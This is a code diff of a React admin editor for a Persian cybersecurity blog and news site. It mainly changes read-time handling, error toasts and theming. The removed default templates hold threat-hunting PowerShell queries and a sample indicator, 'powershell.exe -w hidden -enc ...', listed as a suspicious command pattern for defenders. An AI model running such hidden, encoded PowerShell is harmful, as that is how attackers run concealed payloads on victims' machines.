@@ -59,6 +59,24 @@ import {
 } from "@/lib/contentStore";
 import { MarkdownPreview } from "./MarkdownPreview";
 
+function parseReadTimeMinutes(value: string | number | undefined, fallback = 5) {
+  const digits = String(value ?? "").replace(/[۰-۹٠-٩]/g, digit => {
+    const code = digit.charCodeAt(0);
+    return String(code >= 1776 && code <= 1785 ? code - 1776 : code - 1632);
+  });
+  const minutes = Number(digits.match(/\d+/)?.[0]);
+  return Number.isFinite(minutes) && minutes > 0 ? Math.min(999, minutes) : fallback;
+}
+
+function getSubmittedReadTimeMinutes(form: HTMLFormElement, fallback: number) {
+  const value = new FormData(form).get("readTimeMinutes");
+  return parseReadTimeMinutes(typeof value === "string" ? value : undefined, fallback);
+}
+
+function toPersianDigits(value: number) {
+  return new Intl.NumberFormat("fa-IR").format(value);
+}
+
 interface AdminContentManagerProps {
   onOpenBlogPost?: (slug: string) => void;
   onOpenNewsArticle?: (slug: string) => void;
@@ -168,6 +186,7 @@ export const AdminContentManager: React.FC<AdminContentManagerProps> = ({
     setSaving(true);
     try {
       const res = await adminDeleteCategory(catId);
+      if (!res.ok) { showToast("error", res.message); return; }
       setCategories(res.categories);
       showToast("success", "دسته‌بندی با موفقیت حذف شد.");
     } catch {
@@ -237,75 +256,13 @@ export const AdminContentManager: React.FC<AdminContentManagerProps> = ({
   // BLOG CRUD HANDLERS (v2 Markdown & upsert_content)
   // ============================================================================
   const handleStartNewBlog = () => {
-    const nowId = `post-${Date.now()}`;
-    const defaultMarkdown = `## ۱. کالبدشکافی معماری و روش‌های نفوذ
-
-در این بخش مکانیزم عملکرد و نحوه دور زدن تمهیدات دفاعی را واکاوی می‌کنیم. بدافزارهای استیلر مدرن از تکنیک‌های نوین تزریق کد و فراخوانی APIهای سیستمی استفاده می‌کنند.
-
-\`\`\`powershell
-# نمونه کوئری بررسی وضعیت پردازه‌های مشکوک در سیستم
-Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
-\`\`\`
-
-> ⚠️ **هشدار امنیتی:** بررسی مداوم پردازه‌های مورد اعتماد مرورگر و جلوگیری از تزریق کد به حافظه حیاتی است.
-
-## ۲. روش‌های تشخیص و شکار تهدید (Threat Hunting)
-
-تحلیلگران مرکز عملیات امنیت (SOC) باید الگوهای زیر را در لاگ‌های EDR و SIEM پایش نمایند:
-
-- فراخوانی غیرعادی APIهای ایجاد پردازه (Process Creation)
-- خواندن غیرمجاز حافظه پردازه‌های مرورگر
-- اتصالات شبکه مشکوک به دامنه‌های با شهرت پایین (Low Reputation)
-
-| تکنیک MITRE | شناسه | نام تکنیک |
-|---|---|---|
-| Injection | T1055 | Process Injection |
-| Credentials | T1555 | Credentials from Password Stores |
-| Defense Evasion | T1562 | Impair Defenses |
-`;
-
     setEditingBlog({
-      id: nowId,
-      title: "",
-      subtitle: "",
-      slug: `roham-article-${Date.now().toString().slice(-5)}`,
-      summary: "",
-      category: "استیلر و بدافزار",
-      categoryId: "malware-infostealers",
-      readTime: "۸ دقیقه",
-      readTimeMinutes: 8,
-      date: new Date().toLocaleDateString("fa-IR", { month: "long", year: "numeric" }),
-      publishedAt: new Date().toISOString(),
-      author: "تیم پژوهش امنیت سایبری رهام",
-      authorRole: "Roham Threat Research Labs",
-      difficulty: "تخصصی (Deep-Dive)",
-      keywords: ["Infostealer", "Chromium", "Defense"],
-      tags: ["Infostealer", "Chromium", "Defense"],
-      status: "published",
-      isFeatured: false,
-      views: 1,
-      relatedChapterId: "chapter-1",
-      bodyMarkdown: defaultMarkdown,
-      tldr: [
-        "نکته کلیدی اول خلاصه مدیریتی مقاله در اینجا قرار می‌گیرد.",
-        "نکته کلیدی دوم جهت مطالعه سریع مدیران امنیت.",
-      ],
-      takeaways: [
-        "اعمال پیکربندی سخت‌گیرانه در مرورگرها و نقاط انتهایی",
-        "فعال‌سازی احراز هویت چندعاملی مبتنی بر سخت‌افزار (FIDO2)",
-      ],
-      references: [
-        {
-          title: "Roham Threat Research Labs Archive",
-          url: "https://roham.cyber/research",
-        },
-      ],
-      content: {
-        intro: "",
-        sections: [],
-        conclusion: "",
-        actionableTakeaways: [],
-      },
+      id: `new-${crypto.randomUUID()}`, slug: `article-${crypto.randomUUID()}`,
+      title: "", subtitle: "", summary: "", category: "گزارش‌های فنی و رایت‌آپ", categoryId: "writeups-research",
+      readTime: "۱ دقیقه", readTimeMinutes: 1, date: "", author: "تیم پژوهش رهام", authorRole: "Roham Cyber Defense Lab",
+      difficulty: "متوسط", keywords: [], tags: [], status: "draft", isFeatured: false, views: 0,
+      bodyMarkdown: "", tldr: [], takeaways: [], references: [],
+      content: { intro: "", sections: [], conclusion: "", actionableTakeaways: [] },
     });
     setEditorViewMode("split");
   };
@@ -322,7 +279,7 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
     setEditorViewMode("split");
   };
 
-  const handleSaveBlog = async (e: React.FormEvent) => {
+  const handleSaveBlog = async (e: React.FormEvent<HTMLFormElement>) => {
     e.preventDefault();
     if (!editingBlog) return;
     if (!editingBlog.title.trim() || !editingBlog.summary.trim()) {
@@ -335,6 +292,7 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
     }
 
     setSaving(true);
+    const readTimeMinutes = getSubmittedReadTimeMinutes(e.currentTarget, 8);
     const selectedCat = categories.find((c) => c.name === editingBlog.category || c.slug === editingBlog.categoryId);
     const categoryId = selectedCat?.slug || editingBlog.categoryId || "malware-infostealers";
     const slug = editingBlog.slug.trim() || `article-${Date.now().toString().slice(-6)}`;
@@ -356,7 +314,7 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
           role: editingBlog.authorRole || "Roham Threat Research Labs",
         },
         difficulty: editingBlog.difficulty || "تخصصی (Deep-Dive)",
-        readTimeMinutes: typeof editingBlog.readTimeMinutes === "number" ? editingBlog.readTimeMinutes : parseInt(editingBlog.readTime) || 8,
+        readTimeMinutes,
         isFeatured: !!editingBlog.isFeatured,
         tldr: (editingBlog.tldr || []).map((t) => t.trim()).filter(Boolean),
         takeaways: (editingBlog.takeaways || editingBlog.content?.actionableTakeaways || []).map((t) => t.trim()).filter(Boolean),
@@ -368,9 +326,16 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
     const res = await adminUpsertContent(payload);
     setSaving(false);
     if (res.ok) {
-      if (res.blogPosts) setBlogPosts(res.blogPosts);
+      const savedPost = (res.data as { payload?: BlogPost } | undefined)?.payload;
+      if (savedPost) {
+        setBlogPosts((current) => current.some((post) => post.id === savedPost.id)
+          ? current.map((post) => post.id === savedPost.id ? savedPost : post)
+          : [savedPost, ...current]);
+      } else if (res.blogPosts) {
+        setBlogPosts(res.blogPosts);
+      }
       setEditingBlog(null);
-      showToast("success", res.message || "مقاله وبلاگ با موفقیت در دیتابیس ثبت و منتشر شد.");
+      showToast("success", `${res.message || "مقاله وبلاگ ذخیره شد."} زمان مطالعه: ${toPersianDigits(readTimeMinutes)} دقیقه.`);
     } else {
       showToast("error", res.error || "خطا در ذخیره مقاله");
     }
@@ -381,7 +346,7 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
     if (res.ok) {
       if (res.blogPosts) setBlogPosts(res.blogPosts);
       showToast("success", "مقاله وبلاگ با موفقیت حذف شد.");
-    }
+    } else { showToast("error", res.message); }
   };
 
   const handleToggleBlogStatus = async (post: BlogPost) => {
@@ -398,75 +363,18 @@ Get-Process | Where-Object { $_.Path -like "*\\AppData\\Local\\*" }
           ? "مقاله در وبلاگ عمومی منتشر شد."
           : "مقاله به حالت پیش‌نویس تغییر یافت."
       );
-    }
+    } else { showToast("error", res.message); }
   };
 
   // ============================================================================
   // NEWS CRUD HANDLERS (v2 Markdown & upsert_content)
   // ============================================================================
   const handleStartNewNews = () => {
-    const nowId = `news-${Date.now()}`;
-    const defaultMarkdown = `## ۱. کالبدشکافی فنی حمله و بردار نفوذ
-
-حملات گسترده با استفاده از بردار نفوذ جدید و زنجیره اکسپلویت بحرانی در حیات‌وحش سایبری رصد شده است. مهاجمان با سوءاستفاده از این آسیب‌پذیری به اطلاعات احراز هویت و نشست‌های کاربری دست می‌یابند.
-
-\`\`\`powershell
-# بررسی ردپای ارتباطات مشکوک به زیرساخت C2
-Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443, 8443, 4444) }
-\`\`\`
-
-> ⚠️ **هشدار تحلیل تهدید:** این کمپین از تکنیک‌های مبهم‌سازی (Obfuscation) برای دور زدن آنتی‌ویروس‌ها استفاده می‌کند.
-
-## ۲. راهکارهای مهار و امن‌سازی فوری
-
-1. پایش و اعمال فوری آخرین وصله امنیتی منتشرشده
-2. مسدودسازی شاخص‌های آلودگی (IoCs) در لایه فایروال و DNS
-3. فعال‌سازی قابلیت EDR و بررسی لاگ‌های ایجاد پردازه
-`;
-
     setEditingNews({
-      id: nowId,
-      slug: `security-advisory-${Date.now().toString().slice(-5)}`,
-      title: "",
-      subtitle: "",
-      category: "urgent",
-      categoryLabel: "هشدار فوری و فعال",
-      categoryId: "security-alerts",
-      severity: "CRITICAL",
-      status: "published",
-      isBreaking: false,
-      date: new Date().toLocaleDateString("fa-IR", { month: "long", year: "numeric" }),
-      publishedAt: new Date().toISOString(),
-      readTime: "۵ دقیقه",
-      readTimeMinutes: 5,
-      author: "تحریریه امنیت سایبری و هوش تهدیدات رهام",
-      source: "Roham Threat Intel / CERT",
-      views: 1,
-      cveIds: ["CVE-2026-XXXX"],
-      cvssScore: "9.8",
-      affectedProducts: ["Windows 10 / 11", "Chromium Browsers"],
-      exploitStatus: "در حال بهره‌برداری فعال در حیات‌وحش",
-      summary: "",
-      bodyMarkdown: defaultMarkdown,
-      keyHighlights: [
-        "یافته کلیدی اول این گزارش خبری برای مدیران امنیت",
-        "یافته کلیدی دوم در خصوص نحوه انتشار یا بهره‌برداری",
-      ],
-      iocs: [
-        {
-          type: "Process/Command",
-          value: "powershell.exe -w hidden -enc ...",
-          description: "الگوی اجرای دستور مشکوک در سیستم قربانی",
-        },
-      ],
-      mitigationSteps: [
-        "اعمال فوری آخرین وصله امنیتی منتشرشده توسط سازنده",
-        "پایش لاگ‌های SIEM و مسدودسازی شاخص‌های آلودگی (IoCs)",
-      ],
-      timeline: [{ time: "مهر ۱۴۰۴", event: "ثبت و انتشار بولتن امنیتی در رادار رهام" }],
-      keywords: ["ZeroDay", "SOC Alert", "ThreatHunting"],
-      tags: ["ZeroDay", "SOC Alert", "ThreatHunting"],
-      sections: [],
+      id: `new-${crypto.randomUUID()}`, slug: `news-${crypto.randomUUID()}`,
+      title: "", subtitle: "", summary: "", category: "security-alerts", categoryLabel: "اخبار امنیت", categoryId: "security-alerts",
+      severity: "INFO", status: "draft", isBreaking: false, date: "", readTime: "۱ دقیقه", readTimeMinutes: 1,
+      author: "تحریریه رهام", source: "", views: 0, keywords: [], tags: [], bodyMarkdown: "", keyHighlights: [], iocs: [], sections: [],
     });
     setEditorViewMode("split");
   };
@@ -482,7 +390,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
     setEditorViewMode("split");
   };
 
-  const handleSaveNews = async (e: React.FormEvent) => {
+  const handleSaveNews = async (e: React.FormEvent<HTMLFormElement>) => {
     e.preventDefault();
     if (!editingNews) return;
     if (!editingNews.title.trim() || !editingNews.summary.trim()) {
@@ -495,6 +403,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
     }
 
     setSaving(true);
+    const readTimeMinutes = getSubmittedReadTimeMinutes(e.currentTarget, 5);
     const selectedCat = categories.find((c) => c.name === editingNews.category || c.slug === editingNews.categoryId);
     const categoryId = selectedCat?.slug || editingNews.categoryId || "security-alerts";
     const slug = editingNews.slug.trim() || `news-${Date.now().toString().slice(-6)}`;
@@ -513,6 +422,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
         isBreaking: !!editingNews.isBreaking,
         status: editingNews.status,
         publishedAt: editingNews.publishedAt || new Date().toISOString(),
+        readTimeMinutes,
         source: {
           name: editingNews.source || "Roham Threat Intel / CERT",
           url: editingNews.sourceUrl || "",
@@ -526,9 +436,16 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
     const res = await adminUpsertContent(payload);
     setSaving(false);
     if (res.ok) {
-      if (res.newsArticles) setNewsArticles(res.newsArticles);
+      const savedArticle = (res.data as { payload?: NewsArticle } | undefined)?.payload;
+      if (savedArticle) {
+        setNewsArticles((current) => current.some((article) => article.id === savedArticle.id)
+          ? current.map((article) => article.id === savedArticle.id ? savedArticle : article)
+          : [savedArticle, ...current]);
+      } else if (res.newsArticles) {
+        setNewsArticles(res.newsArticles);
+      }
       setEditingNews(null);
-      showToast("success", res.message || "گزارش خبری با موفقیت در رادار تهدیدات ثبت شد.");
+      showToast("success", `${res.message || "گزارش خبری ذخیره شد."} زمان مطالعه: ${toPersianDigits(readTimeMinutes)} دقیقه.`);
     } else {
       showToast("error", res.error || "خطا در ذخیره خبر");
     }
@@ -539,7 +456,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
     if (res.ok) {
       if (res.newsArticles) setNewsArticles(res.newsArticles);
       showToast("success", "گزارش خبری از رادار حذف شد.");
-    }
+    } else { showToast("error", res.message); }
   };
 
   const handleToggleNewsStatus = async (article: NewsArticle) => {
@@ -556,14 +473,15 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
           ? "خبر امنیتی در رادار منتشر شد."
           : "خبر به حالت پیش‌نویس تغییر یافت."
       );
-    }
+    } else { showToast("error", res.message); }
   };
 
   const handleResetAllDefaults = async () => {
     const res = await adminResetDefaultContent();
+    if (!res.ok) { showToast("error", res.message); return; }
     setBlogPosts(res.blogPosts);
     setNewsArticles(res.newsArticles);
-    showToast("success", "مقالات وبلاگ و اخبار امنیتی به محتوای استاندارد اولیه بازنشانی شدند.");
+    showToast("success", res.message);
   };
 
   // ============================================================================
@@ -576,34 +494,34 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
     const blogEstimatedMinutes = Math.max(1, Math.ceil(blogWordCount / 180));
 
     return (
-      <div className="rounded-2xl bg-slate-900 border border-slate-800 p-6 space-y-6">
+      <div className="rounded-2xl admin-surface border admin-border p-6 space-y-6">
         {/* Editor Top Bar */}
-        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-4 border-b border-slate-800 pb-4">
+        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-4 border-b admin-border pb-4">
           <div className="space-y-1">
             <div className="flex items-center gap-2.5">
-              <FileText className="w-5 h-5 text-emerald-400" />
-              <h2 className="text-base font-extrabold text-white">
-                ویرایشگر مقالات وبلاگ تخصصی رهام (معماری مدرن Markdown)
+              <FileText className="w-5 h-5 admin-accent" />
+              <h2 className="text-base font-extrabold admin-ink">
+                ویرایش مقاله
               </h2>
-              <span className="px-2 py-0.5 rounded-full bg-emerald-500/20 text-emerald-300 font-mono text-[10px] font-bold border border-emerald-500/30">
-                API v2.0
+              <span className="px-2 py-0.5 rounded-full admin-accent-soft admin-accent font-mono text-[10px] font-bold border admin-accent-border">
+                پیش‌نمایش زنده
               </span>
             </div>
-            <p className="text-xs text-slate-400">
-              ویرایش یکپارچه متادیتا و متن Markdown با پیش‌نمایش بلادرنگ و ارسال مستقیم به اندپوینت استاندارد <code className="text-emerald-400 font-mono text-[11px]">upsert_content</code>
+            <p className="text-xs admin-muted">
+              متن را ویرایش کنید، پیش‌نمایش را ببینید و وضعیت انتشار را انتخاب کنید.
             </p>
           </div>
 
           <div className="flex items-center gap-2">
             {/* View Mode Switcher */}
-            <div className="flex items-center p-1 rounded-xl bg-slate-950 border border-slate-800 text-xs">
+            <div className="flex items-center p-1 rounded-xl admin-canvas border admin-border text-xs">
               <button
                 type="button"
                 onClick={() => setEditorViewMode("split")}
                 className={`flex items-center gap-1.5 px-3 py-1.5 rounded-lg font-bold transition-colors cursor-pointer ${
                   editorViewMode === "split"
-                    ? "bg-emerald-500 text-slate-950 shadow-sm"
-                    : "text-slate-400 hover:text-white"
+                    ? "admin-primary admin-ink shadow-sm"
+                    : "admin-muted hover:admin-ink"
                 }`}
                 title="نمای همزمان ادیتور و پیش‌نمایش"
               >
@@ -615,8 +533,8 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                 onClick={() => setEditorViewMode("edit")}
                 className={`flex items-center gap-1.5 px-3 py-1.5 rounded-lg font-bold transition-colors cursor-pointer ${
                   editorViewMode === "edit"
-                    ? "bg-emerald-500 text-slate-950 shadow-sm"
-                    : "text-slate-400 hover:text-white"
+                    ? "admin-primary admin-ink shadow-sm"
+                    : "admin-muted hover:admin-ink"
                 }`}
                 title="فقط ویرایشگر متنی"
               >
@@ -628,8 +546,8 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                 onClick={() => setEditorViewMode("preview")}
                 className={`flex items-center gap-1.5 px-3 py-1.5 rounded-lg font-bold transition-colors cursor-pointer ${
                   editorViewMode === "preview"
-                    ? "bg-emerald-500 text-slate-950 shadow-sm"
-                    : "text-slate-400 hover:text-white"
+                    ? "admin-primary admin-ink shadow-sm"
+                    : "admin-muted hover:admin-ink"
                 }`}
                 title="فقط پیش‌نمایش زنده"
               >
@@ -640,7 +558,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
 
             <button
               onClick={() => setEditingBlog(null)}
-              className="flex items-center gap-1.5 px-3 py-2 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-300 text-xs font-bold cursor-pointer"
+              className="flex items-center gap-1.5 px-3 py-2 rounded-xl admin-soft hover:admin-soft admin-muted text-xs font-bold cursor-pointer"
             >
               <X className="w-4 h-4" />
               <span>انصراف</span>
@@ -650,32 +568,32 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
 
         <form onSubmit={handleSaveBlog} className="space-y-6 text-xs">
           {/* Metadata Card */}
-          <div className="rounded-2xl bg-slate-950/70 border border-slate-800 p-5 space-y-4">
-            <div className="flex items-center justify-between border-b border-slate-850 pb-3">
-              <span className="text-xs font-extrabold text-slate-200 flex items-center gap-2">
-                <Tag className="w-4 h-4 text-emerald-400" />
+          <div className="rounded-2xl admin-canvas border admin-border p-5 space-y-4">
+            <div className="flex items-center justify-between border-b admin-border pb-3">
+              <span className="text-xs font-extrabold admin-ink flex items-center gap-2">
+                <Tag className="w-4 h-4 admin-accent" />
                 <span>شناسنامه و متادیتای مقاله</span>
               </span>
-              <span className="text-[11px] text-slate-400 font-mono">
+              <span className="text-[11px] admin-muted font-mono">
                 slug: /{editingBlog.slug || "..."}
               </span>
             </div>
 
             <div className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
               <div className="md:col-span-2 space-y-1.5">
-                <label className="font-bold text-slate-300 block">عنوان اصلی مقاله *</label>
+                <label className="font-bold admin-muted block">عنوان اصلی مقاله *</label>
                 <input
                   type="text"
                   required
                   value={editingBlog.title}
                   onChange={(e) => setEditingBlog({ ...editingBlog, title: e.target.value })}
                   placeholder="مثال: کالبدشکافی عمیق روش‌های نوین بایپس App-Bound Encryption..."
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-white font-bold focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink font-bold focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">دسته‌بندی تخصصی *</label>
+                <label className="font-bold admin-muted block">دسته‌بندی تخصصی *</label>
                 <select
                   value={editingBlog.category}
                   onChange={(e) => {
@@ -686,7 +604,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                       categoryId: selCat?.slug || editingBlog.categoryId,
                     });
                   }}
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-white focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                 >
                   {categories
                     .filter((c) => c.targetType === "all" || c.targetType === "blog")
@@ -699,18 +617,18 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               </div>
 
               <div className="md:col-span-2 space-y-1.5">
-                <label className="font-bold text-slate-300 block">زیرعنوان تحلیلی (Subtitle)</label>
+                <label className="font-bold admin-muted block">زیرعنوان تحلیلی (Subtitle)</label>
                 <input
                   type="text"
                   value={editingBlog.subtitle || ""}
                   onChange={(e) => setEditingBlog({ ...editingBlog, subtitle: e.target.value })}
                   placeholder="چگونه توسعه‌دهندگان بدافزار مکانیزم جدید کروم را دور می‌زنند؟"
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-slate-200 focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">سطح دشواری فنی</label>
+                <label className="font-bold admin-muted block">سطح دشواری فنی</label>
                 <select
                   value={editingBlog.difficulty}
                   onChange={(e) =>
@@ -719,7 +637,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                       difficulty: e.target.value as BlogPost["difficulty"],
                     })
                   }
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-white focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                 >
                   <option value="مقدماتی">مقدماتی</option>
                   <option value="متوسط">متوسط</option>
@@ -729,39 +647,47 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">نامک آدرس مستقیم (URL Slug)</label>
+                <label className="font-bold admin-muted block">نامک آدرس مستقیم (URL Slug)</label>
                 <input
                   type="text"
                   value={editingBlog.slug}
                   onChange={(e) => setEditingBlog({ ...editingBlog, slug: e.target.value })}
                   dir="ltr"
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-emerald-400 font-mono text-left focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-accent font-mono text-left focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">نویسنده / پژوهشگاه</label>
+                <label className="font-bold admin-muted block">نویسنده / پژوهشگاه</label>
                 <input
                   type="text"
                   value={editingBlog.author}
                   onChange={(e) => setEditingBlog({ ...editingBlog, author: e.target.value })}
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-white focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">زمان تخمینی مطالعه</label>
+                <label className="font-bold admin-muted block">زمان تخمینی مطالعه (دقیقه)</label>
                 <input
-                  type="text"
-                  value={editingBlog.readTime}
-                  onChange={(e) => setEditingBlog({ ...editingBlog, readTime: e.target.value })}
-                  placeholder="مثال: ۱۱ دقیقه"
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-white focus:border-emerald-500 focus:outline-none"
+                  type="number"
+                  name="readTimeMinutes"
+                  min={1}
+                  max={999}
+                  required
+                  dir="ltr"
+                  value={editingBlog.readTimeMinutes ?? parseReadTimeMinutes(editingBlog.readTime, 8)}
+                  onChange={(e) => {
+                    const raw = e.target.value;
+                    const minutes = raw ? Math.min(999, Math.max(1, Number(raw))) : undefined;
+                    setEditingBlog({ ...editingBlog, readTime: minutes ? `${minutes} دقیقه` : "", readTimeMinutes: minutes });
+                  }}
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="md:col-span-3 space-y-1.5">
-                <label className="font-bold text-slate-300 block">
+                <label className="font-bold admin-muted block">
                   تگ‌ها و کلیدواژه‌ها (جداشده با کاما انگلیسی ,)
                 </label>
                 <input
@@ -777,13 +703,13 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                   }}
                   dir="ltr"
                   placeholder="AppBoundEncryption, Chromium, Infostealer, DPAPI"
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl px-3.5 py-2.5 text-emerald-400 font-mono text-left focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl px-3.5 py-2.5 admin-accent font-mono text-left focus:admin-accent-border focus:outline-none"
                 />
               </div>
             </div>
 
             {/* Status & Featured Toggles */}
-            <div className="flex flex-wrap items-center gap-6 pt-3 border-t border-slate-855">
+            <div className="flex flex-wrap items-center gap-6 pt-3 border-t admin-border">
               <label className="flex items-center gap-2 cursor-pointer">
                 <input
                   type="checkbox"
@@ -796,7 +722,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                   }
                   className="w-4 h-4 accent-emerald-500 rounded"
                 />
-                <span className="font-bold text-slate-200">
+                <span className="font-bold admin-ink">
                   انتشار عمومی فوری در وبلاگ (Published)
                 </span>
               </label>
@@ -820,7 +746,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
             {/* Summary & TL;DR Grid */}
             <div className="grid grid-cols-1 md:grid-cols-2 gap-4 pt-2">
               <div className="space-y-1.5">
-                <label className="font-bold text-slate-300 block">
+                <label className="font-bold admin-muted block">
                   چکیده کوتاه مقاله (نمایش در کارت‌های وبلاگ) *
                 </label>
                 <textarea
@@ -829,12 +755,12 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                   value={editingBlog.summary}
                   onChange={(e) => setEditingBlog({ ...editingBlog, summary: e.target.value })}
                   placeholder="خلاصه دو یا سه جمله‌ای برای معرفی مقاله در لیست مقالات..."
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl p-3 text-slate-200 leading-relaxed focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl p-3 admin-ink leading-relaxed focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="space-y-1.5">
-                <label className="font-bold text-emerald-400 block">
+                <label className="font-bold admin-accent block">
                   خلاصه مدیریتی (TL;DR — هر خط یک نکته کلیدی)
                 </label>
                 <textarea
@@ -844,12 +770,12 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                     setEditingBlog({ ...editingBlog, tldr: e.target.value.split("\n") })
                   }
                   placeholder="تکنیک‌های قدیمی DPAPI منسوخ شده‌اند.&#10;استیلرها با تزریق کد کلید را از حافظه استخراج می‌کنند."
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl p-3 text-slate-200 leading-relaxed focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl p-3 admin-ink leading-relaxed focus:admin-accent-border focus:outline-none"
                 />
               </div>
 
               <div className="md:col-span-2 space-y-1.5">
-                <label className="font-bold text-emerald-400 block">
+                <label className="font-bold admin-accent block">
                   چک‌لیست دفاعی و اقدامات کلیدی (Takeaways — هر خط یک مورد)
                 </label>
                 <textarea
@@ -866,7 +792,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                     })
                   }
                   placeholder="محدودسازی دسترسی به دایرکتوری User Data مرورگر&#10;کوتاه کردن طول عمر کوکی‌ها و پیاده‌سازی DPoP"
-                  className="w-full bg-slate-900 border border-slate-800 rounded-xl p-3 text-slate-200 leading-relaxed focus:border-emerald-500 focus:outline-none"
+                  className="w-full admin-surface border admin-border rounded-xl p-3 admin-ink leading-relaxed focus:admin-accent-border focus:outline-none"
                 />
               </div>
             </div>
@@ -876,20 +802,20 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
           <div className="space-y-3">
             <div className="flex flex-wrap items-center justify-between gap-3">
               <div className="flex items-center gap-2">
-                <span className="text-sm font-extrabold text-white">
+                <span className="text-sm font-extrabold admin-ink">
                   بدنه اصلی مقاله (Markdown Body)
                 </span>
-                <span className="text-[11px] font-mono text-slate-400">
+                <span className="text-[11px] font-mono admin-muted">
                   {blogWordCount} کلمه · {blogCharCount} کاراکتر · مطالعه حدود {blogEstimatedMinutes} دقیقه
                 </span>
               </div>
 
               {/* Fast Markdown Toolbar */}
-              <div className="flex flex-wrap items-center gap-1.5 bg-slate-950 p-1.5 rounded-xl border border-slate-800 text-xs">
+              <div className="flex flex-wrap items-center gap-1.5 admin-canvas p-1.5 rounded-xl border admin-border text-xs">
                 <button
                   type="button"
                   onClick={() => insertMarkdownSnippet("h2", "blog")}
-                  className="px-2 py-1 rounded bg-slate-900 hover:bg-slate-800 text-slate-300 font-bold cursor-pointer"
+                  className="px-2 py-1 rounded admin-surface hover:admin-soft admin-muted font-bold cursor-pointer"
                   title="تیتر سطح ۲"
                 >
                   ## تیتر ۲
@@ -897,7 +823,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                 <button
                   type="button"
                   onClick={() => insertMarkdownSnippet("h3", "blog")}
-                  className="px-2 py-1 rounded bg-slate-900 hover:bg-slate-800 text-slate-300 font-bold cursor-pointer"
+                  className="px-2 py-1 rounded admin-surface hover:admin-soft admin-muted font-bold cursor-pointer"
                   title="تیتر سطح ۳"
                 >
